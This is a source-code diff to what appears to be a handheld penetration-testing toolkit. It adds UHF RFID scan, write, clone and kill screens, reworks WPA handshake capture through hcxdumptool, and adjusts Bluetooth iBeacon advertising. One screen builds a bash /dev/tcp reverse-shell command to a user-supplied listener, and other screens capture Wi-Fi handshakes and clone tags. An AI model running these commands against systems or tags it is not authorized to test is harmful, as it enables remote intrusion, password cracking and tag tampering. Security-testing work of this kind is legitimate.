@@ -18,12 +18,14 @@
 
 #include "tool_screens.h"
 
+#include "eapol_count.h"
 #include "redteam_install.h"
 
 #include "favorites_actions.h"
 #include "launch_catalog.h"
 #include "cap_screens.h"
 #include "gps_screens.h"
+#include "uhf_screens.h"
 #include "network_library.h"
 #include "audio.h"
 #include "ble_scan.h"
@@ -6278,14 +6280,9 @@ Screen make_loot_console(VM& vm, AssetManager& assets, const Stage& st) {
 int count_eapol_markers(const std::string& path) {
     std::ifstream in(path, std::ios::binary);
     if (!in) return -1;
-    std::vector<char> buf(256 * 1024);
-    in.read(buf.data(), static_cast<std::streamsize>(buf.size()));
-    const auto n = static_cast<size_t>(in.gcount());
-    int hits = 0;
-    for (size_t i = 0; i + 1 < n; ++i) {
-        if (static_cast<uint8_t>(buf[i]) == 0x88 && static_cast<uint8_t>(buf[i + 1]) == 0x8e) ++hits;
-    }
-    return hits;
+    std::vector<uint8_t> buf(256 * 1024);
+    in.read(reinterpret_cast<char*>(buf.data()), static_cast<std::streamsize>(buf.size()));
+    return kvx::redteam::count_eapol_in_buffer(buf.data(), static_cast<size_t>(in.gcount()));
 }
 
 Screen make_check_handshakes(VM& vm, AssetManager& assets, const Stage& st) {
@@ -6604,6 +6601,21 @@ std::string tool_help(ToolId id) {
                "installs the Debian packages, then fetches responder and enum4linux-ng from GitHub "
                "(those two are not in Debian apt). Needs internet + the admin password.\n\n"
                "evil-ssdp is not included.";
+    case ToolId::UhfScan:
+        return "UHF Scan\n\nInventory EPC Class1 Gen2 tags on Unit UHF-RFID.\n\n"
+               "S single  C start/stop  P pause  O reorder once  X clear  V save CSV  B beep\n"
+               "Rows stay in first-seen order; ~cm is a rough RSSI estimate (not a tape).\n"
+               "6 open tag  4 back\n\nNeeds: Unit on Grove UART /dev/serial0 @ 115200, dialout.";
+    case ToolId::UhfLocate:
+        return "UHF Locate\n\nGeiger-style find for one EPC. Stronger/weaker, not distance.\n\n"
+               "Esc stops. Power step-down is optional in Settings.";
+    case ToolId::UhfWrite:
+        return "UHF Write\n\nWrites one selected tag only. Refuses if 0 or 2+ tags respond.\n"
+               "Verify after write. Own/authorized tags only.";
+    case ToolId::UhfLockKill:
+        return "UHF Lock / Kill\n\nIrreversible. Needs Advanced in Settings, single tag, type LOCK or KILL.";
+    case ToolId::UhfSettings:
+        return "UHF Settings\n\nRegion (required first run), TX power 18–26 dBm, hopping, Q/session.";
     default:
         return "";
     }
@@ -6691,7 +6703,10 @@ Screen make_reverse_shell(VM& vm, AssetManager& assets, const Stage& st) {
             return make_info(vm, assets, "Reverse Shell", "Enter a listener as host:port (e.g. 10.0.0.5:4444).");
         if (Screen need = require_root_session(vm, assets, id, "run:" + st.arg); need) return need;
         const std::string tgt = host + ":" + std::to_string(port);
-        const std::string cmd = "bash -i >& /dev/tcp/" + host + "/" + std::to_string(port) + " 0>&1";
+        // The inner shell's I/O goes to the socket, so nothing streams here; say so.
+        const std::string cmd = "echo 'dialed " + tgt +
+                                " - shell I/O is on your listener; Esc closes'; "
+                                "bash -i >& /dev/tcp/" + host + "/" + std::to_string(port) + " 0>&1";
         return make_run(vm, assets, "Reverse Shell",
                         root_stream_worker("reverse shell -> " + tgt, {"/bin/bash", "-c", cmd}), tool_help(id));
     }
@@ -6970,12 +6985,17 @@ Screen make_wifi_handshake(VM& vm, AssetManager& assets, const Stage& st) {
                          "capture needs monitor mode.");
     if (Screen miss = offer_if_missing(vm, assets, "Handshake / PMKID", {"hcxdumptool"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
+    if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
     const std::string mon = platform::load_monitor_iface();
-    const std::string cmd =
-        "mkdir -p /tmp/kvxputerzero-captures; exec hcxdumptool -i " + mon +
-        " -w /tmp/kvxputerzero-captures/wpa-$(date +%Y%m%d-%H%M%S).pcapng";
+    std::error_code ec;
+    fs::create_directories("/tmp/kvxputerzero-captures", ec);
+    const std::string file = "/tmp/kvxputerzero-captures/wpa-" + timestamp_name() + ".pcapng";
+    // monitor_tcpdump_worker holds the adapter in monitor mode (modern hcxdumptool no
+    // longer sets it itself) and runs the given command on the held capture iface.
     return make_run(vm, assets, "Handshake / PMKID",
-                    root_stream_worker("capturing on " + mon, {"/bin/bash", "-c", cmd}), tool_help(id));
+                    monitor_tcpdump_worker("capture -> " + file, mon,
+                                           {which_bin("hcxdumptool"), "-i", mon, "-w", file}),
+                    tool_help(id));
 }
 
 // Build the Evil Portal orchestration script: open rogue AP (hostapd) + DHCP/wildcard
@@ -7169,18 +7189,37 @@ Screen make_kvxgotchi(VM& vm, AssetManager& assets, const Stage& st) {
                          "harvesting needs monitor mode.");
     if (Screen miss = offer_if_missing(vm, assets, "Kvxgotchi", {"hcxdumptool"})) return miss;
     if (Screen need = require_root_session(vm, assets, id, st.name); need) return need;
-    return std::make_unique<screen::KvxgotchiScreen>(vm, assets, platform::load_monitor_iface());
+    if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, st.name);
+    return std::make_unique<screen::KvxgotchiScreen>(vm, assets, platform::load_monitor_iface(),
+                                                     which_bin("hcxdumptool"));
 }
 
 // iBeacon: advertise an Apple iBeacon frame via BlueZ mgmt (btmgmt). The advertising
 // instance lives in the controller; registered on entry, removed on Esc.
+// Lowest Bluetooth controller index present (hciN under /sys/class/bluetooth).
+// Falls back to 0 when none can be read, so the behaviour is unchanged on a
+// single-controller device but a non-hci0 controller now works too.
+std::string first_bt_index() {
+    int best = -1;
+    std::error_code ec;
+    for (const auto& de : fs::directory_iterator("/sys/class/bluetooth", ec)) {
+        const std::string n = de.path().filename().string();
+        if (n.rfind("hci", 0) != 0) continue;
+        char* end = nullptr;
+        const long idx = std::strtol(n.c_str() + 3, &end, 10);
+        if (end && *end == '\0' && idx >= 0 && (best < 0 || idx < best)) best = static_cast<int>(idx);
+    }
+    return std::to_string(best < 0 ? 0 : best);
+}
+
 Worker ibeacon_worker(std::string advhex, std::string label) {
     return [advhex, label](Cancel& cancel, const Log& log, const Status& status) {
         std::string out, err;
         status("starting advertisement...");
-        platform::sudo_exec({"btmgmt", "--index", "0", "power", "on"}, out, err);
-        platform::sudo_exec({"btmgmt", "--index", "0", "le", "on"}, out, err);
-        if (!platform::sudo_exec({"btmgmt", "--index", "0", "add-adv", "-d", advhex, "1"}, out, err)) {
+        const std::string idx = first_bt_index();
+        platform::sudo_exec({"btmgmt", "--index", idx, "power", "on"}, out, err);
+        platform::sudo_exec({"btmgmt", "--index", idx, "le", "on"}, out, err);
+        if (!platform::sudo_exec({"btmgmt", "--index", idx, "add-adv", "-d", advhex, "1"}, out, err)) {
             log("add-adv failed: " + (err.empty() ? out : err));
             status("error");
             return;
@@ -7189,7 +7228,7 @@ Worker ibeacon_worker(std::string advhex, std::string label) {
         status("advertising... (Esc to stop)");
         while (!cancel) sleep_cancel(cancel, 500);
         std::string o2, e2;
-        platform::sudo_exec({"btmgmt", "--index", "0", "rm-adv", "1"}, o2, e2);
+        platform::sudo_exec({"btmgmt", "--index", idx, "rm-adv", "1"}, o2, e2);
         log("advertisement removed.");
         status("stopped");
     };
@@ -7420,6 +7459,14 @@ std::unique_ptr<screen::KvxScreen> make_channel_tool_menu(viewmodel::BaseViewMod
     if (cid == "ethernet") {
         e.push_back({"Link status", [&vm]() { nav(vm, ToolId::None, "ethlink"); }});
         for (const auto* d : tools) add_tool(d);
+    } else if (cid == "uhf") {
+        add_by_id(ToolId::UhfScan);
+        add_by_id(ToolId::UhfRead);
+        add_by_id(ToolId::UhfWrite);
+        add_by_id(ToolId::UhfLocate);
+        add_by_id(ToolId::UhfLibrary);
+        add_by_id(ToolId::UhfLockKill);
+        add_by_id(ToolId::UhfSettings);
     } else if (cid == "gps") {
         add_by_id(ToolId::GpsMap);
         add_by_id(ToolId::Recon);
@@ -7886,6 +7933,39 @@ std::unique_ptr<screen::KvxScreen> make_tool_run_screen(viewmodel::BaseViewModel
     case ToolId::GpsBaud:
     case ToolId::GpsFolder:
         if (Screen s = make_gps_tool_screen(vm, assets, id, param)) return s;
+        break;
+    case ToolId::UhfScan:
+    case ToolId::UhfDetails:
+    case ToolId::UhfRead:
+    case ToolId::UhfReadPaste:
+    case ToolId::UhfReadRun:
+    case ToolId::UhfWrite:
+    case ToolId::UhfWriteEpc:
+    case ToolId::UhfWriteUser:
+    case ToolId::UhfWriteAccess:
+    case ToolId::UhfWriteRun:
+    case ToolId::UhfClone:
+    case ToolId::UhfLocate:
+    case ToolId::UhfLibrary:
+    case ToolId::UhfLibImportJson:
+    case ToolId::UhfLockKill:
+    case ToolId::UhfLockRun:
+    case ToolId::UhfKill:
+    case ToolId::UhfKillConfirm:
+    case ToolId::UhfSettings:
+    case ToolId::UhfSetRegion:
+    case ToolId::UhfAboutRegion:
+    case ToolId::UhfSetPower:
+    case ToolId::UhfSetSession:
+    case ToolId::UhfSetQ:
+    case ToolId::UhfSetTimeout:
+    case ToolId::UhfSetLowBat:
+    case ToolId::UhfSetUart:
+    case ToolId::UhfSetName:
+    case ToolId::UhfSetNotes:
+    case ToolId::UhfInfo:
+    case ToolId::UhfDebug:
+        if (Screen s = make_uhf_tool_screen(vm, assets, id, param)) return s;
         break;
     case ToolId::UartShell: return make_uart_shell(vm, assets, st);
     case ToolId::BusScan: return make_bus_scan(vm, assets);
